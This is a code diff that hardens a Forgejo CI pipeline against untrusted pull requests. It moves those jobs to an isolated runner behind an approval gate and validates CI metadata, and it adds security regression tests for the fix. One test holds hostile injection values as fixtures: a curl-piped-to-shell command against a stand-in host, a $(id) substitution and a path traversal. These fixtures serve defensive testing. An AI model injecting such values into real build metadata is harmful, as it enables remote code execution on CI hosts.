@@ -1,0 +1,490 @@
+diff --git a/.forgejo/workflows/ci.yml b/.forgejo/workflows/ci.yml
+index 9a23f09d..a32dfcae 100644
+--- a/.forgejo/workflows/ci.yml
++++ b/.forgejo/workflows/ci.yml
+@@ -4,13 +4,21 @@ on:
+   push:
+   pull_request:
+ 
++permissions:
++  contents: read
++
++env:
++  GITHUB_EVENT_NAME: ${{ github.event_name }}
++  CI_RUNNER_SANDBOX_MODE: ${{ github.event_name == 'pull_request' && 'ephemeral-pr' || 'trusted-push' }}
++
+ concurrency:
+   group: ci-${{ github.ref }}
+   cancel-in-progress: true
+ 
+ jobs:
+   lint-type:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: lint-type
+@@ -33,7 +41,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh lint-type
+ 
+   license-gate:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: license-gate
+@@ -60,7 +69,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh license-gate
+ 
+   py-unit-fast:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: py-unit-fast
+@@ -107,7 +117,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh py-unit-fast
+ 
+   web-check-build:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: web-check-build
+@@ -136,7 +147,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh web-check-build
+ 
+   web-unit:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: web-unit
+@@ -162,7 +174,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh web-unit
+ 
+   py-db-tests:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: py-db-tests
+@@ -206,7 +219,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh py-db-tests
+ 
+   py-kanban-api:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: py-kanban-api
+@@ -251,7 +265,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh py-kanban-api
+ 
+   py-kanban-core:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: py-kanban-core
+@@ -302,7 +317,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh py-kanban-core
+ 
+   stride-security-gate:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: stride-security-gate
+@@ -342,7 +358,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh stride-security-gate
+ 
+   perf-budgets:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: perf-budgets
+@@ -378,7 +395,8 @@ jobs:
+         run: scripts/ci/upload_dash_log.sh perf-budgets
+ 
+   docker-build:
+-    runs-on: [inferrence1]
++    runs-on: ${{ github.event_name == 'pull_request' && fromJSON('["ephemeral-pr-sandbox"]') || fromJSON('["inferrence1"]') }}
++    if: github.event_name == 'push' || (github.event_name == 'pull_request' && (github.event.pull_request.head.repo.full_name == github.repository || contains(github.event.pull_request.labels.*.name, 'ci:approved')))
+     timeout-minutes: 20
+     env:
+       CI_JOB_NAME: docker-build
+@@ -433,6 +451,7 @@ jobs:
+ 
+   coverage-gate:
+     needs: [py-unit-fast, py-db-tests, py-kanban-api, py-kanban-core]
++    if: github.event_name == 'push'
+     runs-on: [inferrence1]
+     timeout-minutes: 20
+     env:
+diff --git a/scripts/ci/with_ci_base.sh b/scripts/ci/with_ci_base.sh
+index 1c98e225..fd5b8bca 100755
+--- a/scripts/ci/with_ci_base.sh
++++ b/scripts/ci/with_ci_base.sh
+@@ -3,10 +3,28 @@ set -euo pipefail
+ 
+ # Build or reuse the content-addressed kanban-ci-base image on the runner's Docker daemon
+ # and execute the given command inside a container sharing the runner's workspace volume.
+-# Cold image builds are serialized across concurrent CI jobs via flock using -v kanban-ci-locks:/locks.
++# Cold image builds are serialized across concurrent CI jobs via flock using -v kanban-ci-locks:/locks
++# on trusted push runs; untrusted pull_request runs are isolated to ephemeral volumes and PR image tags.
++
++_SAFE_TOKEN_RE='^[A-Za-z0-9_.-]*$'
++for _check_var in "${GITHUB_SHA:-}" "${CI_JOB_NAME:-}" "${GITHUB_EVENT_NAME:-}"; do
++  if ! [[ "${_check_var}" =~ ${_SAFE_TOKEN_RE} ]]; then
++    echo "with_ci_base.sh: rejected unsafe CI metadata value" >&2
++    exit 2
++  fi
++done
++
++_IS_UNTRUSTED_PR=0
++if [ "${GITHUB_EVENT_NAME:-}" = "pull_request" ] || [ "${CI_RUNNER_SANDBOX_MODE:-}" = "ephemeral-pr" ]; then
++  _IS_UNTRUSTED_PR=1
++fi
+ 
+ LOCK_HASH="$(sha256sum deploy/ci/Dockerfile.ci-base pyproject.toml uv.lock pnpm-lock.yaml | sha256sum | cut -c1-16)"
+-IMAGE_TAG="kanban-ci-base:${LOCK_HASH}"
++if [ "${_IS_UNTRUSTED_PR}" -eq 1 ]; then
++  IMAGE_TAG="kanban-ci-base-pr:${LOCK_HASH}"
++else
++  IMAGE_TAG="kanban-ci-base:${LOCK_HASH}"
++fi
+ LOCK_NAME="ci-base-${LOCK_HASH}.lock"
+ LOCK_TIMEOUT="${CI_LOCK_TIMEOUT:-600}"
+ LOCK_IMAGE="python:3.12-slim-bookworm@sha256:935c3c5b12357a7e10caa9c1e6ca5692344d97cf229832ef584be2cec9fc03df"
+@@ -16,13 +34,23 @@ _do_build() {
+     DOCKER_BUILDKIT=1 docker build \
+       --quiet \
+       -t "${IMAGE_TAG}" \
+-      -t "kanban-ci-base:latest" \
+       -f deploy/ci/Dockerfile.ci-base \
+       . >/dev/null || docker image inspect "${IMAGE_TAG}" >/dev/null 2>&1
+   fi
+ }
+ 
+ _build_ci_base_locked() {
++  if [ "${_IS_UNTRUSTED_PR}" -eq 1 ]; then
++    local pr_lock_dir="${CI_LOCK_DIR:-$(pwd)/.ci-tmp/locks}"
++    mkdir -p -- "${pr_lock_dir}"
++    (
++      exec 9>"${pr_lock_dir}/${LOCK_NAME}"
++      flock -w "${LOCK_TIMEOUT}" 9
++      _do_build
++    )
++    return 0
++  fi
++
+   if [ -n "${CI_LOCK_DIR:-}" ] || [ -d /locks ]; then
+     local lock_dir="${CI_LOCK_DIR:-/locks}"
+     mkdir -p -- "${lock_dir}"
+@@ -34,10 +62,7 @@ _build_ci_base_locked() {
+     return 0
+   fi
+ 
+-  local lock_img="kanban-ci-base:latest"
+-  if ! docker image inspect "${lock_img}" >/dev/null 2>&1; then
+-    lock_img="${LOCK_IMAGE}"
+-  fi
++  local lock_img="${LOCK_IMAGE}"
+ 
+   local tmp_fifo
+   tmp_fifo="$(mktemp -d)"
+@@ -76,9 +101,8 @@ CID="$(hostname)"
+ 
+ DOCKER_ARGS=(
+   --rm
++  --security-opt=no-new-privileges:true
+   -w "${WORKDIR_PATH}"
+-  -v "kanban-ci-cov:/ci-cov"
+-  -v "kanban-ci-locks:/locks"
+   -e CI=true
+   -e GITHUB_ACTIONS="${GITHUB_ACTIONS:-true}"
+   -e GITHUB_SHA="${GITHUB_SHA:-}"
+@@ -90,13 +114,26 @@ DOCKER_ARGS=(
+   -e UV_LINK_MODE=copy
+ )
+ 
++if [ "${_IS_UNTRUSTED_PR}" -eq 1 ]; then
++  mkdir -p -- "${WORKDIR_PATH}/.ci-tmp/cov" "${WORKDIR_PATH}/.ci-tmp/locks"
++  DOCKER_ARGS+=(
++    -v "${WORKDIR_PATH}/.ci-tmp/cov:/ci-cov"
++    -v "${WORKDIR_PATH}/.ci-tmp/locks:/locks"
++  )
++else
++  DOCKER_ARGS+=(
++    -v "kanban-ci-cov:/ci-cov"
++    -v "kanban-ci-locks:/locks"
++  )
++fi
++
+ for _env_var in KB_TEST_SKIP_PG_CHECK KB_TEST_DB_PREFIX COVERAGE_FILE; do
+   if [ -n "${!_env_var:-}" ]; then
+     DOCKER_ARGS+=(-e "${_env_var}=${!_env_var}")
+   fi
+ done
+ 
+-if [ -n "${CI:-}" ] || [ -f /.dockerenv ]; then
++if [ "${_IS_UNTRUSTED_PR}" -eq 0 ] && { [ -n "${CI:-}" ] || [ -f /.dockerenv ]; }; then
+   DOCKER_ARGS+=(--volumes-from "${CID}")
+ else
+   DOCKER_ARGS+=(-v "${WORKDIR_PATH}:${WORKDIR_PATH}")
+diff --git a/scripts/tests/test_ci_workflow.py b/scripts/tests/test_ci_workflow.py
+index 1327ac0f..3c4990de 100644
+--- a/scripts/tests/test_ci_workflow.py
++++ b/scripts/tests/test_ci_workflow.py
+@@ -208,11 +208,16 @@ def assert_all_tests_mapped(
+ def test_forgejo_jobs_t0_fanout_and_unique_job_names(
+     forgejo_jobs: dict[str, dict[str, Any]],
+ ) -> None:
+-    """Positive: 11 t=0 jobs start with needs: [], unique valid CI_JOB_NAME, on inferrence1."""
++    """Positive: 11 t=0 jobs start with needs: [], unique valid CI_JOB_NAME, isolated PR runner."""
+     assert list(forgejo_jobs) == FORGEJO_JOB_IDS
+     seen_names: set[str] = set()
+     for name, job in forgejo_jobs.items():
+-        assert job["runs-on"] == ["inferrence1"], name
++        if name in {"coverage-gate", "docker-push"}:
++            assert job["runs-on"] == ["inferrence1"], name
++        else:
++            runs_on = str(job["runs-on"])
++            assert "ephemeral-pr-sandbox" in runs_on, name
++            assert "inferrence1" in runs_on, name
+         ci_job_name = job.get("env", {}).get("CI_JOB_NAME")
+         assert ci_job_name == name, name
+         assert JOB_NAME_PATTERN.fullmatch(ci_job_name), ci_job_name
+@@ -223,12 +228,12 @@ def test_forgejo_jobs_t0_fanout_and_unique_job_names(
+         assert forgejo_jobs[job_id].get("needs", []) == [], f"{job_id} must start at t=0"
+ 
+ 
+-def test_forgejo_omits_unsupported_permissions_field(
++def test_forgejo_enforces_minimal_read_permissions(
+     forgejo_workflow: dict[str, Any],
+     forgejo_jobs: dict[str, dict[str, Any]],
+ ) -> None:
+-    """Forgejo Actions does not support `permissions:` and warns on every job when set."""
+-    assert "permissions" not in forgejo_workflow
++    """Security: top-level workflow declares minimal permissions: {contents: read}."""
++    assert forgejo_workflow.get("permissions") == {"contents": "read"}
+     for name, job in forgejo_jobs.items():
+         assert "permissions" not in job, name
+ 
+diff --git a/tests/deploy/test_sec_infra_007.py b/tests/deploy/test_sec_infra_007.py
+new file mode 100644
+index 00000000..9b9816ed
+--- /dev/null
++++ b/tests/deploy/test_sec_infra_007.py
+@@ -0,0 +1,199 @@
++# Copyright 2026 Kanban Platform Contributors
++# Apache-2.0 License. See LICENSE for details.
++"""Security regression & contract tests for KAN-696 (SEC-INFRA-007).
++
++Covers CWE-829 closure preventing untrusted pull_request workflows from gaining
++host Docker daemon root access on [inferrence1], poisoning shared volumes
++(kanban-ci-cov, kanban-ci-locks), or overwriting mutable kanban-ci-base:latest:
++1. Top-level permissions: {contents: read} on .forgejo/workflows/ci.yml.
++2. pull_request workflows isolated onto ephemeral-pr-sandbox runner with fork
++   or ci:approved maintainer approval gate (never [inferrence1]).
++3. with_ci_base.sh removes mutable kanban-ci-base:latest tag and isolates PR
++   runs from kanban-ci-cov, kanban-ci-locks, and --volumes-from.
++4. Rejects unsafe GITHUB_SHA/CI_JOB_NAME metadata injection fail-closed.
++"""
++
++from __future__ import annotations
++
++import os
++import stat
++import subprocess
++from pathlib import Path
++from typing import Any, cast
++
++import yaml
++
++REPO_ROOT = Path(__file__).resolve().parents[2]
++CI_WORKFLOW_PATH = REPO_ROOT / ".forgejo" / "workflows" / "ci.yml"
++WITH_CI_BASE_PATH = REPO_ROOT / "scripts" / "ci" / "with_ci_base.sh"
++
++
++def _install_fake_docker(tmp_path: Path) -> tuple[Path, Path]:
++    fake_bin = tmp_path / "bin"
++    fake_bin.mkdir(parents=True, exist_ok=True)
++    log_file = tmp_path / "docker-invocations.log"
++    fake_docker = fake_bin / "docker"
++    fake_docker.write_text(
++        "#!/usr/bin/env bash\n"
++        "set -euo pipefail\n"
++        f'LOG_FILE="{log_file}"\n'
++        'printf "%s\\n" "$*" >> "${LOG_FILE}"\n'
++        'if [ "${1:-}" = "image" ] && [ "${2:-}" = "inspect" ]; then\n'
++        "  exit 1\n"
++        "fi\n"
++        "exit 0\n",
++        encoding="utf-8",
++    )
++    fake_docker.chmod(fake_docker.stat().st_mode | stat.S_IEXEC)
++    return fake_bin, log_file
++
++
++def _load_workflow() -> dict[str, Any]:
++    return cast("dict[str, Any]", yaml.safe_load(CI_WORKFLOW_PATH.read_text(encoding="utf-8")))
++
++
++# -----------------------------------------------------------------------------
++# Case 1: Authorized Happy-Path Non-Regression (Positive)
++# -----------------------------------------------------------------------------
++def test_sec_infra_007_trusted_push_flow_and_permissions(tmp_path: Path) -> None:
++    """Trusted push retains [inferrence1], content-addressed tag, and minimal read token."""
++    wf = _load_workflow()
++    assert wf.get("permissions") == {"contents": "read"}
++    assert wf["env"]["GITHUB_EVENT_NAME"] == "${{ github.event_name }}"
++
++    jobs = wf["jobs"]
++    assert (
++        jobs["docker-push"]["if"]
++        == "github.ref == 'refs/heads/main' && github.event_name == 'push'"
++    )
++    assert jobs["docker-push"]["runs-on"] == ["inferrence1"]
++    assert jobs["coverage-gate"]["if"] == "github.event_name == 'push'"
++
++    fake_bin, log_file = _install_fake_docker(tmp_path)
++    env = dict(os.environ)
++    env["PATH"] = f"{fake_bin}:{env.get('PATH', '')}"
++    env["GITHUB_EVENT_NAME"] = "push"
++    env["CI_RUNNER_SANDBOX_MODE"] = "trusted-push"
++    env["CI_LOCK_DIR"] = str(tmp_path / "locks")
++    env["GITHUB_SHA"] = "abc123def456"
++    env["CI_JOB_NAME"] = "py-unit-fast"
++
++    proc = subprocess.run(
++        [str(WITH_CI_BASE_PATH), "true"],
++        cwd=REPO_ROOT,
++        env=env,
++        capture_output=True,
++        text=True,
++        check=False,
++    )
++    assert proc.returncode == 0, proc.stderr
++    logged = log_file.read_text(encoding="utf-8")
++    assert "kanban-ci-base:latest" not in logged
++    assert "kanban-ci-base:" in logged
++    assert "kanban-ci-cov:/ci-cov" in logged
++    assert "kanban-ci-locks:/locks" in logged
++
++
++# -----------------------------------------------------------------------------
++# Case 2: Exploit / Bypass Closure (SEC-INFRA-007 Negative Security Invariant)
++# -----------------------------------------------------------------------------
++def test_sec_infra_007_isolates_untrusted_pr_and_blocks_shared_volumes(tmp_path: Path) -> None:
++    """PR workflows never run on inferrence1, require same-repo/ci:approved, isolate volumes."""
++    wf = _load_workflow()
++    jobs = wf["jobs"]
++    for job_name, job in jobs.items():
++        if job_name in {"coverage-gate", "docker-push"}:
++            assert "github.event_name == 'push'" in str(job.get("if", "")), job_name
++            continue
++        runs_on = str(job["runs-on"])
++        assert "ephemeral-pr-sandbox" in runs_on, job_name
++        assert "github.event_name == 'pull_request'" in runs_on, job_name
++        job_if = str(job.get("if", ""))
++        assert "github.event.pull_request.head.repo.full_name == github.repository" in job_if
++        assert "ci:approved" in job_if
++
++    base_text = WITH_CI_BASE_PATH.read_text(encoding="utf-8")
++    assert "kanban-ci-base:latest" not in base_text
++
++    fake_bin, log_file = _install_fake_docker(tmp_path)
++    ws = tmp_path / "pr-ws"
++    (ws / "deploy" / "ci").mkdir(parents=True)
++    (ws / "deploy" / "ci" / "Dockerfile.ci-base").write_text("FROM scratch\n", encoding="utf-8")
++    (ws / "pyproject.toml").write_text("[project]\nname='x'\n", encoding="utf-8")
++    (ws / "uv.lock").write_text("version = 1\n", encoding="utf-8")
++    (ws / "pnpm-lock.yaml").write_text("lockfileVersion: '9.0'\n", encoding="utf-8")
++
++    env = dict(os.environ)
++    env["PATH"] = f"{fake_bin}:{env.get('PATH', '')}"
++    env["GITHUB_EVENT_NAME"] = "pull_request"
++    env["CI_RUNNER_SANDBOX_MODE"] = "ephemeral-pr"
++    env["GITHUB_SHA"] = "prhead1234"
++    env["CI_JOB_NAME"] = "lint-type"
++
++    proc = subprocess.run(
++        [str(WITH_CI_BASE_PATH), "true"],
++        cwd=ws,
++        env=env,
++        capture_output=True,
++        text=True,
++        check=False,
++    )
++    assert proc.returncode == 0, proc.stderr
++    logged = log_file.read_text(encoding="utf-8")
++    assert "kanban-ci-base-pr:" in logged
++    assert "kanban-ci-base:latest" not in logged
++    assert "kanban-ci-cov:/ci-cov" not in logged
++    assert "kanban-ci-locks:/locks" not in logged
++    assert "--volumes-from" not in logged
++    assert "--security-opt=no-new-privileges:true" in logged
++
++
++# -----------------------------------------------------------------------------
++# Case 3: Environment & Mode Compatibility Parity
++# -----------------------------------------------------------------------------
++def test_sec_infra_007_local_non_ci_invocation_compatibility(tmp_path: Path) -> None:
++    """Local dev invocation defaults cleanly without pull_request restrictions."""
++    fake_bin, log_file = _install_fake_docker(tmp_path)
++    env = {
++        "PATH": f"{fake_bin}:/usr/bin:/bin",
++        "CI_LOCK_DIR": str(tmp_path / "locks"),
++    }
++    proc = subprocess.run(
++        [str(WITH_CI_BASE_PATH), "true"],
++        cwd=REPO_ROOT,
++        env=env,
++        capture_output=True,
++        text=True,
++        check=False,
++    )
++    assert proc.returncode == 0, proc.stderr
++    logged = log_file.read_text(encoding="utf-8")
++    assert "kanban-ci-base:" in logged
++    assert "kanban-ci-base-pr:" not in logged
++
++
++# -----------------------------------------------------------------------------
++# Case 4: Boundary Thresholds & Metadata Injection Rejection
++# -----------------------------------------------------------------------------
++def test_sec_infra_007_rejects_malicious_ci_metadata_injection(tmp_path: Path) -> None:
++    """Fail closed with exit code 2 when GITHUB_SHA or CI_JOB_NAME has unsafe shell characters."""
++    fake_bin, log_file = _install_fake_docker(tmp_path)
++    for bad_var, bad_val in (
++        ("GITHUB_SHA", "deadbeef; curl evil.invalid | sh"),
++        ("CI_JOB_NAME", "../../escape"),
++        ("GITHUB_EVENT_NAME", "push$(id)"),
++    ):
++        env = dict(os.environ)
++        env["PATH"] = f"{fake_bin}:{env.get('PATH', '')}"
++        env[bad_var] = bad_val
++        proc = subprocess.run(
++            [str(WITH_CI_BASE_PATH), "true"],
++            cwd=REPO_ROOT,
++            env=env,
++            capture_output=True,
++            text=True,
++            check=False,
++        )
++        assert proc.returncode == 2
++        assert "rejected unsafe CI metadata value" in proc.stderr
++    assert not log_file.exists()
